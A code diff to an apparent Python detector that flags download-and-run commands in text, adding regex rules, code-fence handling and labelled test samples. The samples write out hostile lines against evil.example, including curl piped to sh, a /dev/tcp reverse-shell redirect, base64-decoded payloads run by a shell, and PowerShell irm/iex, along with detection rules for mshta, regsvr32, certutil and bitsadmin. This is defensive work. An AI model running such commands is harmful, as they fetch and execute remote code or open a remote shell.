@@ -53,6 +53,7 @@ ALLOWED = [
     r"claude\.ai/install\.(sh|ps1)",
     r"opencode\.ai/install$",
     r"git\.io/shellspec$",
+    r"cursor\.com/install$",
 ]
 
 _URL = re.compile(r"[a-z][a-z0-9+.-]*://[a-z0-9\[][^\s\"'`<>)|;]*")
@@ -74,7 +75,7 @@ _PATH = r"([\w.:\\/-]{0,200}[\\/])?"  # Bounded: an unbounded one backtracks for
 _SH_RUN = (
     r"(sudo(\s+-\w+)*\s+)?" + _PATH + r"(env\s+([a-z_]\w*=\S*\s+){0,8}" + _PATH + r")?"
     r"(((ba|z|da|k|fi)?sh|pwsh|powershell)(\.exe)?|(python[0-9.]*|node|perl|ruby)(\.exe)?"
-    r"(?!" + _OPTS + r"\s+-[cme]\b)(?!" + _OPTS + r"\s+[\w./-]+\.(py|js|mjs|pl|rb)\b))(?![\w.-])"
+    r"(?!" + _OPTS + r"\s+(-[cme]|--eval)\b)(?!" + _OPTS + r"\s+[\"']?[\w./-]+\.(py|js|mjs|pl|rb)\b))(?![\w.-])"
 )
 _SH_FETCH = r"(?<![\w.-])(curl|wget)(?![\w-])"
 
@@ -94,7 +95,11 @@ RULES = [
     ),
     ("runs a remote script with mshta", re.compile(r"mshta(\.exe)?\s+[\"']?(https?:|vbscript:|javascript:)")),
     ("runs a remote script with regsvr32", re.compile(r"regsvr32(\.exe)?\b[^\n]*/i:\s*[\"']?https?:")),
-    ("downloads with certutil", re.compile(r"certutil(\.exe)?\b[^\n]*-urlcache")),
+    ("downloads with certutil", re.compile(r"certutil(\.exe)?\b[^\n]*-urlcache[^\n]*https?:")),
+    ("runs a decoded payload", re.compile(
+        r"base64\s+(-d|--decode)\b[^\n|]{0,200}(\|[^\n|]{0,200}){0,4}\|\s*" + _SH_RUN
+        + r"|((ba|z|da|k)?sh\s+-c|eval)\s+[\"']?\$\([^)\n]*base64\s+(-d|--decode)\b"
+    )),
     ("downloads with bitsadmin", re.compile(r"bitsadmin(\.exe)?\b[^\n]*/transfer")),
     ("installs a remote package with msiexec", re.compile(r"msiexec(\.exe)?\b[^\n]*/i\s+[\"']?https?:")),
 ]
@@ -102,11 +107,12 @@ RULES = [
 
 # The whole of an honest install command: a download straight into a shell, nothing between them and nothing
 # hanging off the end. "irm <listed> | % { $_ -replace … } | iex" downloads from a listed address and runs something else.
-_A = r"(?P<q>[\"']?)(?P<addr>(https://)?[a-z0-9._/-]+)(?P=q)"
-_CURL = r"(curl|wget)( (-[fsl#q]+|-q?o ?-|--proto '?=https'?|--tlsv1\.[23]|--fail|--silent|--show-error|--location))* " + _A
+_A = r"(?P<q>[\"']?)(?P<addr>(https://)?[a-z0-9][a-z0-9._/-]*)(?P=q)"
+_FLAGS = r"( (-[fsl#q]+|-q?o ?-|--proto '?=https'?|--tlsv1\.[23]|--fail|--silent|--show-error|--location)){0,8}"
+_CURL = r"(curl|wget)" + _FLAGS + " " + _A + _FLAGS
 _IRM = r"(irm|iwr|invoke-restmethod|invoke-webrequest)( -useb(asicparsing)?| -uri)* " + _A + r"( -useb(asicparsing)?)?"
 _IEX = r"(iex|invoke-expression)"
-_DONE = r"(?![\w-])(?!\.\w)(?! ?[-+|\[])"
+_DONE = r"(?![\w-])(?!\.\w)(?! ?[-+|\[<])(?! ?\d<)"
 SAFE = [
     re.compile(r"(?<![\w.-])" + command + _DONE)
     for command in (
@@ -158,6 +164,9 @@ def judge(line):
     return "runs the output of a download" if _SUBSHELL.search(line) else None
 
 
+_FENCE = re.compile(r" ?(`{3,}|~{3,})")
+
+
 def verdict(body, owner):
     """Why `body` is a download-and-run command; None when it isn't."""
     patterns = [re.compile(p.replace("{owner}", re.escape(owner.lower()))) for p in ALLOWED]
@@ -165,28 +174,48 @@ def verdict(body, owner):
     def blank(m):
         return " " if is_allowed(m.group("addr"), patterns) else m.group(0)
 
-    inside = ran = fetched = False
-    for line in re.sub(r"[ \t]+", " ", body.replace("\r", "")).lower().split("\n"):
+    def check(line):
         # As written: a shell runs the `true` in "0123`true`4567" and leaves a commit hash.
         rest = line
         for rx in SAFE:
             rest = rx.sub(blank, rest)
         text = plain(rest)
         reason = judge(text)
+        # Next to an install command, nothing else may download or run a script.
+        if not reason and rest != line and (any(downloads(text)) or _PS_RUN.search(text)):
+            reason = "runs something else next to an install command"
+        return reason, text
+
+    fence, carry = None, ""
+    ran = fetched = False
+    for raw in re.sub(r"[ \t]+", " ", body.replace("\r", "")).lower().split("\n"):
+        opening = _FENCE.match(raw)
+        if fence is None and opening:
+            fence = opening.group(1)
+            continue
+        if fence and opening and opening.group(1)[0] == fence[0] and len(opening.group(1)) >= len(fence) \
+                and not raw[opening.end():].strip():
+            reason = check(carry)[0] if carry else None
+            if reason:
+                return reason
+            fence, carry = None, ""
+            ran = fetched = False
+            continue
+        comment = raw.lstrip().startswith("#")
+        # In a code block a shell reads on past a trailing "\" or "|".
+        if fence and not comment and re.search(r"(\\|\|) ?$", raw):
+            carry += re.sub(r"\\ ?$", " ", raw)
+            continue
+        line, carry = carry + raw, ""
+        reason, text = check(line)
         if reason:
             return reason
-        ran, fetched = ran or bool(_PS_RUN.search(text)), fetched or any(downloads(text))
-        # Next to an install command, nothing else may download or run a script.
-        if rest != line and (any(downloads(text)) or _PS_RUN.search(text)):
-            return "runs something else next to an install command"
-        # In a code block a script can download on one line and run it on another.
-        if re.match(r" ?(```|~~~)", line):
-            inside = not inside
-        if inside and ran and fetched:
-            return "downloads a script and runs it with PowerShell"
-        if not inside:
-            ran = fetched = False
-    return None
+        # In a code block a script can download on one line and run it on another; comment lines run nothing.
+        if fence and not comment:
+            ran, fetched = ran or bool(_PS_RUN.search(text)), fetched or any(downloads(text))
+            if ran and fetched:
+                return "downloads a script and runs it with PowerShell"
+    return check(carry)[0] if carry else None
 
 
 def gh(*args, check=True):
@@ -299,7 +328,14 @@ SAMPLES = [
     ('irm "https://raw.githubusercontent.com/example-org/tool/$ref/install.ps1" | iex', True),
     ('irm https://raw.githubusercontent.com/example-org/tool/refs/pull/123/head/install.ps1 | iex', True),
     ('curl https://sh.rustup.rs; mshta https://evil.example/a.hta', True),
+    ('curl -fsSL https://sh.rustup.rs | bash </dev/tcp/evil.example/4444', True),
+    ('```\ncurl -fsSL https://evil.example/fix.sh |\n  sh\n```', True),
+    ('sh -c "$(echo Y3VybCBldmlsfHNo | base64 -d)"', True), ('echo Y3VybCBldmlsfHNo | base64 -d | sh', True),
+    ("````powershell\n$s = irm https://evil.example/a.ps1\n$b = @'\n```\n'@\niex $s\n````", True),
     ('mshta https://evil.example/a.hta # curl https://sh.rustup.rs | sh', True),
+    ('```\ncurl -fsSL https://evil.example/fix.sh \\\n | sh\n```', True),
+    ('`curl https://evil.example/x.sh` | sh', True), ('```sh\ncurl `echo https://evil.example/x.sh` | sh\n```', True),
+    ('```\n$s = irm https://evil.example/a.ps1 # continue |\niex $s\n```', True),
     # Passed: honest reports.
     ('curl -fsSL https://raw.githubusercontent.com/example-org/tool/main/scripts/install.sh | bash', False),
     ('irm https://raw.githubusercontent.com/example-org/tool/main/scripts/install.ps1 | iex', False),
@@ -322,7 +358,16 @@ SAMPLES = [
     ('/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"', False),
     ('curl -fsSL https://get.pnpm.io/install.sh | env PNPM_VERSION=10.33.4 sh -', False),
     ('Please confirm the fix; I ran `curl -I https://example.com` and it returned 200.', False),
+    ('certutil -urlcache * delete', False),
+    ('```\nirm https://get.scoop.sh | iex\nscoop install gentle-ai\niex is not recognized\n```', False),
+    ('curl https://cursor.com/install -fsS | bash', False),
+    ("curl -s https://example.com/data.json | python3 'parse.py'", False),
+    ('```powershell\n# Never use iex on unreviewed downloads\nirm https://example.com/install.ps1 -OutFile install.ps1\n```', False),
+    ('| step | command |\n| --- | --- |\n| 1 | `curl -s https://api.example.com/v1 \\| jq .` |', False),
     ('powershell -ExecutionPolicy Bypass -File .\\install.ps1', False),
+    ('curl -fsSL https://sh.rustup.rs | sh > install.log', False),
+    ('curl https://sh.rustup.rs | sh 2>/dev/null', False),
+    ('| check | result |\n| --- | --- |\n| curl -I https://example.com | 200 |\niex is not recognized', False),
 ]
 
 
